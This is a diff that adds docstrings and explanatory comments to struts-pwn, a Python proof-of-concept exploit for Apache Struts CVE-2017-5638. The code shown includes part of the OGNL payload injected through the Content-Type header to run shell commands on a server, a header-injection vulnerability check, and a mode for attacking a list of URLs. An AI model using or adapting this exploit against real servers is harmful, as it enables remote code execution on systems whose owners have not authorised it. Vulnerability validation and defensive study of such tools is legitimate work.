@@ -1,5 +1,12 @@
 #!/usr/bin/env python3
 # coding=utf-8
+"""Proof-of-concept exploit for Apache Struts CVE-2017-5638.
+
+The script builds a crafted multipart/form-data request that triggers the
+OGNL evaluation bug fixed in the Struts 2 framework. It is intentionally small
+and focused on validating whether a single endpoint is affected or executing a
+command on an already confirmed vulnerable target.
+"""
 # *****************************************************
 # struts-pwn: Apache Struts CVE-2017-5638 Exploit
 # Author:
@@ -53,6 +60,15 @@ do_check = args.do_check if args.do_check else None
 
 
 def url_prepare(url):
+    """Normalize a target URL before issuing a request.
+
+    The script escapes embedded fragments and spaces and adds an HTTP scheme
+    when the caller passes a bare hostname or path.
+
+    Example:
+        >>> url_prepare('127.0.0.1:8080/struts2-showcase/index.action')
+        'http://127.0.0.1:8080/struts2-showcase/index.action'
+    """
     url = url.replace('#', '%23')
     url = url.replace(' ', '%20')
     if ('://' not in url):
@@ -61,10 +77,27 @@ def url_prepare(url):
 
 
 def exploit(url, cmd):
+    """Send a payload that triggers OGNL execution against a vulnerable endpoint.
+
+    Args:
+        url: Target URL to test. The function normalizes it before sending.
+        cmd: Shell command to execute on the vulnerable server.
+
+    Returns:
+        The response body returned by the target, or an error string when the
+        request fails.
+
+    Example:
+        >>> exploit('http://127.0.0.1:8080/struts2-showcase/index.action', 'id')
+        'uid=...'
+    """
     url = url_prepare(url)
     print('\n[*] URL: %s' % (url))
     print('[*] CMD: %s' % (cmd))
 
+    # The OGNL payload is embedded into the Content-Type value. Struts 2
+    # evaluates that expression during request parsing, enabling command
+    # execution through Java's ProcessBuilder when the target is vulnerable.
     payload = "%{(#_='multipart/form-data')."
     payload += "(#dm=@ognl.OgnlContext@DEFAULT_MEMBER_ACCESS)."
     payload += "(#_memberAccess?"
@@ -119,11 +152,24 @@ def exploit(url, cmd):
 
 
 def check(url):
+    """Check whether a target appears to be vulnerable.
+
+    Args:
+        url: URL of the application endpoint being evaluated.
+
+    Returns:
+        True if the crafted Content-Type triggers an observable header injection,
+        otherwise False.
+    """
     url = url_prepare(url)
     print('\n[*] URL: %s' % (url))
 
     random_string = ''.join(random.choice('abcdefghijklmnopqrstuvwxyz') for i in range(7))
 
+    # The probe relies on an HTTP header side effect: vulnerable Struts instances
+    # evaluate the OGNL expression and add an HTTP header with a random value.
+    # The check therefore looks for a matching response header rather than a
+    # direct shell result, which keeps the validation logic lightweight.
     payload = "%{#context['com.opensymphony.xwork2.dispatcher.HttpServletResponse']."
     payload += "addHeader('%s','%s')}.multipart/form-data" % (random_string, random_string)
     headers = {
@@ -147,6 +193,18 @@ def check(url):
 
 
 def main(url=url, usedlist=usedlist, cmd=cmd, do_check=do_check):
+    """Entry point for the command-line interface.
+
+    Args:
+        url: Optional single target URL.
+        usedlist: Optional path to a newline-delimited list of URLs.
+        cmd: Shell command to run when exploitation is requested.
+        do_check: Whether to perform a vulnerability-only probe instead of an
+            exploit.
+
+    Returns:
+        None. Results are printed directly to stdout.
+    """
     if url:
         if do_check:
             result = check(url)  # Only check for existence of Vulnerablity
